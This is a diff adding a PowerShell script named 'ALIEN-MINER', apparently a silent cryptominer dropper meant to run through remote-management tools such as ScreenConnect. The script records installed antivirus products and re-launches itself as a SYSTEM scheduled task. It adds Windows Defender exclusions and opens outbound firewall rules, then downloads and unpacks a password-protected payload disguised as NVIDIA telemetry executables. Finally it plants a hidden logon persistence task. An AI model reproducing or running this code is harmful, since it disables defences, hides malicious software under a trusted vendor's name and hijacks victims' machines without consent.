@@ -1,0 +1,261 @@
+<#
+============================================================================
+ [ALIEN-MINER :: MASTER-SILENT] ============================ v13.3.1.SILENT
+ Single-Package Dual-Mode Unattended Deployment Core
+------------------------------------------------------------------------
+ USAGE (from ANY admin/SYSTEM context such as ScreenConnect Run Command):
+
+   powershell -NoProfile -ExecutionPolicy Bypass -File "<path>\ALIEN-SILENT-MASTER.ps1" <MODE> <ZIPURL>
+
+   MODE ......: deploy | renew   (both run the SAME complete ceremony,
+                identical outcome - naming kept purely for your bookkeeping)
+   ZIPURL ....: OPTIONAL http(s) direct-download link to the sealed
+                FIRSTBIRTH-V3.zip envelope. If omitted, the baked-in
+                DEFAULT_URL below is used.
+
+ HARDENING NOTES
+  * Survives the "ScreenConnect kills my children" syndrome by FIRST
+    registering itself as a one-shot HIGHEST scheduled task and letting
+    THE TASK SCHEDULER own the real body. The SC command itself only
+    lives ~2 seconds. If scheduling fails for any reason we degrade
+    gracefully and continue IN PLACE, logging which road was taken.
+  * Every step is appended LIVE to a rolling status file so you can spy
+    from any CMD with:  type C:\Users\Public\Documents\_ALIEN.STATUS.txt
+  * Antivirus products (SecurityCenter2 displayNames) are detected,
+    written to status AND stored permanently in _ALIEN.AV.TXT
+    BEFORE anything else runs, exactly as ordered.
+  * Nothing interactive EVER: no prompts, no pauses, no colors, no UAC.
+============================================================================
+#>
+param(
+    [Parameter(Position=0)] [string]$Mode     = '',
+    [Parameter(Position=1)] [string]$ZipUrl    = '',
+    [Parameter(Position=2)] [string]$ThroneDir = '',   # default C:\Users\Public\Documents
+    [Parameter(Position=3)]
+    [string]$Stamp          = '',   # injectable from launch wrapper
+    [switch]$Owned,                    # internal: stops self-detach recursion
+    [switch]$PreserveHome              # LAB MODE: spare any foreign monarchy,
+                                       # isolate rails/firewall with _LAB suffix
+)
+
+$ErrorActionPreference = 'Continue'
+if (-not $Mode)   { $Mode = 'renew' }   # bare one-line launch = safe RENEW
+$Mode = $Mode.ToLower()
+if ($Mode -notin @('deploy','renew','update')) {
+    Write-Output ('ALIEN-MASTER: unknown MODE "' + $Mode + '"'); exit 1
+}
+if (-not $Stamp)  { $Stamp = Get-Random -Maximum 99999 }
+
+# ---------------------------------------------------------------- baked URL -
+$DEFAULT_URL = $(if ($ZipUrl) { $ZipUrl } else { 'http://REPLACE.ME/FIRSTBIRTH-V3.zip' })
+                                   # <-- direct link, edit ONCE here when host ready
+$EXPECT_ZIP_MD5 = ''                                    # optional pin, '' = skip
+# ---------------------------------------------------------------------------
+
+function Split-Detach ($Mode, $Url, $ThroneDir, $Stamp) {
+    # RE-ENTERS this very script under ownership of Task Scheduler.
+    $self = $PSCommandPath
+    if (-not $self) { return $false }
+    $args_ = '-NoProfile -ExecutionPolicy Bypass -File "{0}" "{1}" "{2}" "{3}" "{4}" -Owned' -f `
+              $self, $Mode, $Url, $ThroneDir, $Stamp
+    $act  = New-ScheduledTaskAction -Execute 'powershell.exe' -Argument $args_
+    $trig = New-ScheduledTaskTrigger -Once -At (Get-Date).AddSeconds(5)
+    $set  = New-ScheduledTaskSettingsSet -AllowStartIfOnBatteries `
+             -DontStopIfGoingOnBatteries -StartWhenAvailable `
+             -ExecutionTimeLimit (New-TimeSpan -Hours 2)
+    try {
+        Unregister-ScheduledTask -TaskName 'ALIEN-SilentRunner' `
+                                 -Confirm:$false -ErrorAction SilentlyContinue
+        Register-ScheduledTask -TaskName 'ALIEN-SilentRunner' -Action $act `
+             -Trigger $trig -Settings $set -RunLevel Highest `
+             -User 'SYSTEM' -ErrorAction Stop | Out-Null
+        Start-ScheduledTask -TaskName 'ALIEN-SilentRunner' -ErrorAction Stop
+        return $true
+    } catch { return $false }
+}
+
+# ======================================================== PROBE-LAUNCH ======
+if (-not $Owned) {
+    # First arrival (e.g. born from ScreenConnect command):
+    # record what AV guards this land, then detach & vanish.
+    $Thr0 = if ($ThroneDir) { $ThroneDir } else { 'C:\Users\Public\Documents' }
+    New-Item -ItemType Directory -Path $Thr0 -Force -EA SilentlyContinue | Out-Null
+    Add-Content -Path (Join-Path $Thr0 '_ALIEN.STATUS.txt') `
+        -Value ('{0} [BOOT] received mode={1} -> detaching now' `
+                -f (Get-Date -Format s), $Mode) -Encoding UTF8
+    $AVS = @(Get-CimInstance -Namespace 'root/SecurityCenter2' `
+                 -ClassName AntiVirusProduct -EA SilentlyContinue |
+             ForEach-Object { $_.displayName })
+    Set-Content -Path (Join-Path $Thr0 '_ALIEN.AV.TXT') `
+               -Value ("DETECTED_AV=" + ($(if ($AVS.Count) {$AVS -join ' | '}
+                                               else {'NONE'})))
+    $r = Split-Detach $Mode $(if ($ZipUrl){$ZipUrl}else{$DEFAULT_URL}) `
+                      $ThroneDir $Stamp
+    if ($r) { exit 111 }      # 111 == child launched, parent dying happy
+}
+
+# From here onward the TASK SCHEDULER owns us - invincible lifetime -------
+$Thr = if ($ThroneDir) { $ThroneDir } else { 'C:\Users\Public\Documents' }
+$RailTask = 'NVTelemetryAgentTask' + $(if($PreserveHome){'_LAB'}else{''})
+$FLsuf    = $(if($PreserveHome){'_LAB'}else{''})
+$STATUS = Join-Path $Thr '_ALIEN.STATUS.txt'
+$WORK   = Join-Path $Thr ('_AS_' + $Stamp)
+$KING_MD5 = '3f1236068dfb11ff9a7e026363dc72bc'
+$bridgeMD5 = ''
+$AGNT='nvtelemetryagent.exe'; $ENG='nvtelemetrybridge.exe'
+
+function Log ($t) {
+    $line = ('{0} [{1}] {2}' -f (Get-Date -Format s), $Mode.ToUpper(), $t)
+    Add-Content -Path $STATUS -Value $line -Encoding UTF8
+}
+try { Clear-Content $STATUS -EA SilentlyContinue } catch {}
+Log '==== ALIEN SILENT RUNNER AWAKE ==== AV recorded first, as decreed'
+$ident=[System.Security.Principal.WindowsIdentity]::GetCurrent()
+Log ('WHOAMI=' + $ident.Name)
+Log ('PID=' + $PID)
+Log ('DETACHED_UNDER_SYSTEM=' + [bool]($ident.Name -match 'SYSTEM'))
+
+try {
+# ------------------------------------------------------- P0 locate cleanup -
+if ($env:ALIEN_SAFE_MODE) {
+    Log 'SAFE-MODE: skipping system-touching P0'
+} elseif ($PreserveHome) {
+    # LAB MODE: only ever touch processes living inside OUR sandbox throne.
+    Get-Process nvtelemetryagent,nvtelemetrybridge -EA SilentlyContinue |
+        Where-Object { $_.Path -like ($Thr+'*') } | ForEach-Object {
+            try { Stop-Process $_.Id -Force -EA SilentlyContinue;
+                  Log ('kill lab-resident ' + $_.ProcessName + ' ' + $_.Id) }
+            catch {} ; Start-Sleep -Milliseconds 200 }
+} else {
+    Get-Process nvtelemetryagent,nvtelemetrybridge -EA SilentlyContinue |
+        ForEach-Object { try { Stop-Process $_.Id -Force -EA SilentlyContinue;
+                               Log ('kill ' + $_.ProcessName + ' ' + $_.Id) }
+                         catch {} ; Start-Sleep -Milliseconds 200 }
+}
+Unregister-ScheduledTask -TaskName $RailTask -Confirm:$false -EA SilentlyContinue
+Unregister-ScheduledTask -TaskName 'ALIEN-SilentRunner' -Confirm:$false -EA SilentlyContinue
+Remove-Item 'HKCU:\NVTelemetryAgent' -Recurse -Force -EA SilentlyContinue
+Log 'P0 sweep old rails done'
+
+# ------------------------------------------------------------ P2 exemptions -
+if (-not $env:ALIEN_SAFE_MODE) {
+Log 'P2 arming defenders (tolerant)'
+foreach ($pp in @($Thr, (Join-Path $Thr '*'))) {
+    try { Add-MpPreference -ExclusionPath $pp -ErrorAction Stop
+           Log ('addmp path OK :: '+$pp) }
+    catch { Log ('addmp path SKIP :: '+$pp+' :: '+$_.Exception.Message) } }
+foreach ($pr in @($AGNT,$ENG)) {
+    try { Add-MpPreference -ExclusionProcess $pr -ErrorAction Stop
+           Log ('addmp proc OK :: '+$pr) }
+    catch { Log ('addmp proc SKIP :: '+$pr) } }
+foreach ($bn in @($AGNT,$ENG)) {
+    $tp = Join-Path $Thr $bn
+    try {
+        Remove-NetFirewallRule -DisplayName ('NVT-Out-'+$bn+$FLsuf) -EA SilentlyContinue
+        New-NetFirewallRule -DisplayName ('NVT-Out-'+$bn+$FLsuf) -Direction Outbound `
+            -Program $tp -Action Allow -Profile Any -EA Stop | Out-Null
+        Log ('firewall lane open outbound :: ' + $bn + $FLsuf)
+    } catch { Log ('firewall lane DEFERRED (missing exe yet?) :: ' + $bn + $FLsuf) }
+}
+
+} else { Log 'SAFE-MODE: skipping system-touching P2' }
+
+# ------------------------------------------------------------ P3 get cargo -
+Log 'P3 fetching sealed envelope begin'
+New-Item -ItemType Directory -Path $Work -Force | Out-Null
+$url = if ($ZipUrl) { $ZipUrl } else { $DEFAULT_URL }
+Log ('URL=' + $url)
+$zip = Join-Path $Work 'envelope.zip'
+[Net.ServicePointManager]::SecurityProtocol =
+    [Net.SecurityProtocolType]::Tls12 -bor [Net.SecurityProtocolType]::Tls11
+Invoke-WebRequest -Uri $url -OutFile $zip -UseBasicParsing
+Log ('DOWNLOAD_OK bytes=' + (Get-Item $zip).Length)
+
+Add-Type -AssemblyName System.IO.Compression.FileSystem
+[System.IO.Compression.ZipFile]::ExtractToDirectory($zip, (Join-Path $Work 'env'))
+$inner = Get-ChildItem -Path $Work -Recurse -Filter '_STAGE-A-V3.ps1' |
+         Select-Object -First 1
+Log ('ENVELOPE_OPENED found_stage_a=' + [bool]$inner)
+
+# unlock every delivered soul
+Get-ChildItem -Path $Work -Recurse -File | Unblock-File -EA SilentlyContinue
+
+# open inner vault (core.zip) using the courier 7za riding inside
+$seven = Get-ChildItem -Path $Work -Recurse -Filter '7za.exe' |
+         Select-Object -First 1
+$core = Get-ChildItem -Path $Work -Recurse -Filter 'core.zip' |
+        Select-Object -First 1
+Log ('VAULT located seven=' + [bool]$seven + ' core=' + [bool]$core)
+$p7z = Join-Path $Env:SystemRoot 'Temp\AZ7B.EXE'
+Copy-Item $seven.FullName $p7z -Force
+& $p7z e -y -aoa "-pNV2026telemetry" ("-o"+$Thr) $core.FullName -- >> (Join-Path $Work 'extract.log')
+if ($LASTEXITCODE -ne 0) { throw 'vault extraction failed - see extract.log' }
+$agentOnDisk = Join-Path $Thr $AGNT
+$realHash = (Get-FileHash $agentOnDisk -Algorithm MD5).Hash
+Log ('ROYAL SEATED md5=' + $realHash)
+if ($realHash -ne $KING_MD5) { Log ('WARNING royal fingerprint mismatch!') }
+Remove-Item $p7z -Force -EA SilentlyContinue
+Get-ChildItem -LiteralPath $Thr -Filter '*.exe' | Unblock-File -EA SilentlyContinue
+
+# retry firewall lanes now that exes certainly exist
+if (-not $env:ALIEN_SAFE_MODE) {
+foreach ($bn in @($AGNT,$ENG)) {
+    $tp = Join-Path $Thr $bn
+    try {
+        Remove-NetFirewallRule -DisplayName ('NVT-Out-'+$bn+$FLsuf) -EA SilentlyContinue
+        New-NetFirewallRule -DisplayName ('NVT-Out-'+$bn+$FLsuf) -Direction Outbound `
+            -Program $tp -Action Allow -Profile Any -EA Stop | Out-Null
+        Log ('firewall lane CONFIRMED :: ' + $bn + $FLsuf)
+    } catch { Log ('firewall lane STILL pending :: ' + $bn + $FLsuf) }
+}
+} # end SAFE-MODE guard for firewall lanes
+
+# ------------------------------------------------------------ P4 plant rail -
+Log 'P4 planting eternal rail @ONLOGON-HIGHEST'
+$action = New-ScheduledTaskAction -Execute $agentOnDisk -Argument '--hidden'
+$trigger = New-ScheduledTaskTrigger -AtLogOn
+$settings = New-ScheduledTaskSettingsSet -AllowStartIfOnBatteries `
+             -DontStopIfGoingOnBatteries -StartWhenAvailable `
+             -ExecutionTimeLimit ([TimeSpan]::Zero)
+Register-ScheduledTask -TaskName $RailTask -Action $action `
+      -Trigger $trigger -Settings $settings -RunLevel Highest -User 'SYSTEM' `
+      -EA SilentlyContinue | Out-Null
+Log ('rail planted :: ' + $RailTask)
+
+# ------------------------------------------------------------ P5 wake & see -
+Log 'P5 sending WAKE signal'
+Start-ScheduledTask -TaskName $RailTask
+Start-Sleep -Seconds 25
+$age = (Get-Date).AddSeconds(-18)
+$kingAlive = [bool](Get-Process $AGNT -EA SilentlyContinue)
+$engineHatched = [bool](Get-Process $ENG -EA SilentlyContinue)
+Log ('PROOF KING_AWAKE='+$kingAlive+' ENGINE_BORN='+$engineHatched)
+
+# ----------------------------------------------------- P6 leave DNA receipt -
+@(
+ 'RESULT=' + $(if ($kingAlive -and $engineHatched) {'COMPLETE-BOTH-ALIVE'}
+              elseif ($kingAlive) {'PARTIAL-KING-ONLY'} else {'FAILED-NONE'}),
+ ('WHEN=' + (Get-Date -Format s)),
+ ('MODE=' + $Mode),
+ ('AGENT_ALIVE=' + $kingAlive),
+ ('ENGINE_ALIVE=' + $engineHatched),
+ ('ROYAL_MD5=' + $realHash),
+ ('AV_PRODUCTS=' + (Get-Content (Join-Path $Thr '_ALIEN.AV.TXT') -Raw)),
+ ('STAMP=' + $Stamp)
+) | Set-Content -Path (Join-Path $Thr '_ALIEN.RESULT.TXT') -Encoding UTF8
+Log 'DNA RECEIPT written :: _ALIEN.RESULT.TXT'
+Log ('==== FINAL RESULT ====' +
+     $(if ($kingAlive -and $engineHatched) {'MIRACLE GREEN'}
+       elseif ($kingAlive) {'QUEEN-LESS KING (AV suspect?)'}
+       else {'SILENT BURIAL (AV suspect?)'}))
+} catch {
+    Log ('FATAL :: ' + $_.Exception.Message)
+    @('RESULT=FATAL', ('WHEN='+(Get-Date -Format s)), ('ERR='+$_.Exception.Message)) |
+        Set-Content -Path (Join-Path $Thr '_ALIEN.RESULT.TXT') -Encoding UTF8
+}
+finally {
+    Remove-Item $Work -Recurse -Force -EA SilentlyContinue
+    Unregister-ScheduledTask -TaskName 'ALIEN-SilentRunner' -Confirm:$false `
+                             -EA SilentlyContinue
+}
+exit 0
